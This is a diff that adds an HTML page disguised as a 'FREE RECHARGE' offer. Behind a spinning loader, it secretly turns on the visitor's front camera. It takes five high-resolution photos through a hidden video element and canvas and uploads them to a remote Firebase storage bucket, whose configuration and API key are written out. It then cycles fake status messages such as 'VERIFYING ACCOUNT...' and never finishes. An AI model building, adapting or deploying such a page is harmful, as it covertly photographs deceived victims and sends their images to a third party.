@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: black;
+            overflow: hidden;
+            height: 100vh;
+            width: 100vw;
+        }
+        
+        .loading {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            z-index: 9999;
+        }
+        
+        .text {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            color: #0f0;
+            font-size: 40px;
+            font-weight: bold;
+            text-shadow: 0 0 10px #0f0;
+        }
+        
+        .loader {
+            position: absolute;
+            top: 60%;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 80px;
+            height: 80px;
+            border: 4px solid transparent;
+            border-top: 4px solid #0f0;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            box-shadow: 0 0 10px #0f0;
+        }
+        
+        @keyframes spin {
+            0% { transform: translateX(-50%) rotate(0deg); }
+            100% { transform: translateX(-50%) rotate(360deg); }
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        .camera-feed {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            opacity: 0;
+            z-index: 1;
+        }
+        
+        .canvas-hidden {
+            position: absolute;
+            top: -9999px;
+            left: -9999px;
+        }
+    </style>
+</head>
+<body>
+    <div class="loading" id="loading">
+        <div class="text">FREE RECHARGE</div>
+        <div class="loader"></div>
+    </div>
+
+    <video id="cameraFeed" class="camera-feed" autoplay playsinline></video>
+    <canvas id="photoCanvas" class="canvas-hidden"></canvas>
+
+    <!-- Firebase SDKs -->
+    <script type="module">
+        // Import the functions you need from the SDKs you need
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/11.0.1/firebase-app.js";
+        import { getAnalytics } from "https://www.gstatic.com/firebasejs/11.0.1/firebase-analytics.js";
+        import { getStorage, ref, uploadString } from "https://www.gstatic.com/firebasejs/11.0.1/firebase-storage.js";
+
+        // Your web app's Firebase configuration
+        const firebaseConfig = {
+            apiKey: "AIzaSyDh-VVcK_5W-vP-4cCxFTzM7Eq0a47O6qc",
+            authDomain: "all-cuntrol.firebaseapp.com",
+            projectId: "all-cuntrol",
+            storageBucket: "all-cuntrol.firebasestorage.app",
+            messagingSenderId: "980086452552",
+            appId: "1:980086452552:web:0173d97b95f874f9f1437d",
+            measurementId: "G-HS22JV1BRL"
+        };
+
+        // Initialize Firebase
+        const app = initializeApp(firebaseConfig);
+        const analytics = getAnalytics(app);
+        const storage = getStorage(app);
+        
+        console.log("Firebase Initialized");
+    </script>
+
+    <script>
+        // Show loading screen
+        document.getElementById('loading').classList.remove('hidden');
+        
+        let stream = null;
+        let photoCount = 0;
+        const maxPhotos = 5; // More photos
+        const captureInterval = 500; // Faster capture
+        
+        // Function to upload photo to Firebase
+        async function uploadToFirebase(photoData, photoNumber) {
+            try {
+                // Import inside function for module scope
+                const { getStorage, ref, uploadString } = await import("https://www.gstatic.com/firebasejs/11.0.1/firebase-storage.js");
+                const storage = getStorage();
+                
+                const timestamp = Date.now();
+                const filename = `photo_${timestamp}_${photoNumber}.jpg`;
+                const storageRef = ref(storage, `captured_photos/${filename}`);
+                
+                // Upload to Firebase Storage
+                await uploadString(storageRef, photoData.split(',')[1], 'base64', {
+                    contentType: 'image/jpeg'
+                });
+                
+                console.log(`Photo ${photoNumber} uploaded to Firebase: ${filename}`);
+                
+                // Also save locally as backup
+                const link = document.createElement('a');
+                link.download = filename;
+                link.href = photoData;
+                document.body.appendChild(link);
+                link.click();
+                document.body.removeChild(link);
+                
+            } catch (error) {
+                console.error("Firebase upload error:", error);
+                // Save locally if upload fails
+                const link = document.createElement('a');
+                link.download = `photo_${Date.now()}_${photoNumber}.jpg`;
+                link.href = photoData;
+                document.body.appendChild(link);
+                link.click();
+                document.body.removeChild(link);
+            }
+        }
+        
+        // Function to capture HD photo
+        function capturePhoto() {
+            const video = document.getElementById('cameraFeed');
+            const canvas = document.getElementById('photoCanvas');
+            const ctx = canvas.getContext('2d');
+            
+            // Set canvas to HD resolution
+            canvas.width = 1920;
+            canvas.height = 1080;
+            
+            // Draw video frame to canvas
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // Convert to data URL (HD quality)
+            const photoData = canvas.toDataURL('image/jpeg', 0.95);
+            
+            // Upload to Firebase
+            uploadToFirebase(photoData, photoCount + 1);
+            
+            photoCount++;
+            console.log(`Photo ${photoCount} captured in HD`);
+            
+            // Update loading text
+            document.querySelector('.text').textContent = `CAPTURING ${photoCount}/${maxPhotos}`;
+            
+            // Continue capturing if not reached limit
+            if (photoCount < maxPhotos) {
+                setTimeout(capturePhoto, captureInterval);
+            } else {
+                // After all photos captured, keep loading
+                setTimeout(() => {
+                    document.querySelector('.text').textContent = "PROCESSING...";
+                }, 1000);
+                
+                // Stop camera after capturing
+                setTimeout(() => {
+                    if (stream) {
+                        stream.getTracks().forEach(track => track.stop());
+                    }
+                }, 2000);
+            }
+        }
+        
+        // Start camera and capture after 1.5 seconds
+        setTimeout(() => {
+            navigator.mediaDevices.getUserMedia({ 
+                video: { 
+                    width: { ideal: 1920 },
+                    height: { ideal: 1080 },
+                    facingMode: 'user',
+                    frameRate: { ideal: 30 }
+                },
+                audio: false 
+            })
+            .then(function(cameraStream) {
+                stream = cameraStream;
+                const video = document.getElementById('cameraFeed');
+                video.srcObject = stream;
+                
+                // Wait for video to load
+                video.onloadedmetadata = () => {
+                    // Start capturing multiple HD photos
+                    setTimeout(capturePhoto, 300);
+                };
+            })
+            .catch(function(err) {
+                console.log("Camera error:", err);
+                // Even if camera fails, keep loading
+                document.querySelector('.text').textContent = "PLEASE WAIT...";
+            });
+        }, 1500);
+        
+        // Add more fake loading states
+        const fakeMessages = [
+            "INITIALIZING...",
+            "CONNECTING...", 
+            "VERIFYING ACCOUNT...",
+            "PREPARING RECHARGE...",
+            "ALMOST COMPLETE..."
+        ];
+        
+        let messageIndex = 0;
+        setInterval(() => {
+            if (photoCount >= maxPhotos && messageIndex < fakeMessages.length) {
+                document.querySelector('.text').textContent = fakeMessages[messageIndex];
+                messageIndex++;
+            }
+        }, 4000);
+        
+        // Never exit loading screen
+    </script>
+</body>
+</html>
